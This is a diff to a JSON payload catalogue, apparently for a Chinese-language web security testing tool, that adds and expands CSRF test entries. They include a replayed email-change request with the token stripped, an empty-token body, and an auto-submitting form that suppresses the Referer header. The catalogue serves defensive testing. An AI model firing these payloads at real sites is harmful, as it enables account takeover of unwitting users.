@@ -137,8 +137,8 @@
       "id": "csrf-token-remove",
       "title": "删除 Token 后重放",
       "category": "Token 绕过与检测",
-      "code": "POST /profile/edit\n（抓取正常请求后删除 csrf_token 参数，原样重放）",
-      "desc": "验证服务端是否真正校验 Token：删除参数后仍成功，说明校验缺失或只在前端做。",
+      "code": "POST /profile/edit HTTP/1.1\nHost: target.example\nCookie: session=<会话值>\nContent-Type: application/x-www-form-urlencoded\n\nemail=attacker%40example.com&displayName=demo",
+      "desc": "抓取正常请求后删除 csrf_token 参数再重放；仍成功说明服务端校验缺失或只在前端校验。",
       "tags": ["csrf", "token", "test"],
       "vars": [],
       "risk": "attack",
@@ -148,8 +148,8 @@
       "id": "csrf-token-empty",
       "title": "Token 置空或复用",
       "category": "Token 绕过与检测",
-      "code": "csrf_token=",
-      "desc": "把 Token 置空、改成固定值、或复用其他会话的 Token，检查服务端是只判断存在还是与会话绑定校验。",
+      "code": "csrf_token=&email=attacker%40example.com&displayName=demo",
+      "desc": "把 Token 置空、改成固定值，或复用其他会话的 Token，检查服务端是只判断存在还是与会话绑定。",
       "tags": ["csrf", "token", "bypass"],
       "vars": [],
       "risk": "attack",
@@ -168,10 +168,10 @@
     },
     {
       "id": "csrf-samesite-check",
-      "title": "SameSite 属性检查",
+      "title": "SameSite 属性检查（响应头）",
       "category": "防护验证",
       "code": "Set-Cookie: session={{session}}; SameSite=Lax; Secure; HttpOnly",
-      "desc": "检查会话 Cookie 是否设置 SameSite=Lax / Strict。Chrome 默认 Lax 会拦截跨站 POST 携带 Cookie，但顶级导航 GET 仍会带上，GET 型 CSRF 仍需防护。",
+      "desc": "检测项：查看会话 Cookie 是否设置 SameSite=Lax / Strict。Chrome 默认 Lax 会拦截跨站 POST 携带 Cookie，但顶级导航 GET 仍会带上，GET 型 CSRF 仍需防护。",
       "tags": ["csrf", "cookie", "samesite", "check"],
       "vars": [
         { "name": "session", "label": "会话值", "placeholder": "填写测试会话的 Cookie 值", "example": "" }
@@ -263,6 +263,23 @@
       ],
       "risk": "attack",
       "source": "PortSwigger"
+    },
+    {
+      "id": "csrf-referrer-meta",
+      "title": "meta 去除 Referer 后自动提交",
+      "category": "Token 绕过与检测",
+      "code": "<meta name=\"referrer\" content=\"no-referrer\">\n<form action=\"{{action}}\" method=\"POST\">\n  <input name=\"email\" value=\"attacker@example.com\">\n</form>\n<script>document.forms[0].submit()</script>",
+      "desc": "页面加 no-referrer 后请求不带 Referer，用于验证服务端是否把 Referer 为空当成合法或直接放行；依赖 Referer 白名单时通常会被拦。",
+      "tags": [
+        "csrf",
+        "referer",
+        "bypass"
+      ],
+      "vars": [
+        "action"
+      ],
+      "risk": "attack",
+      "source": "公开资料"
     }
   ]
 }
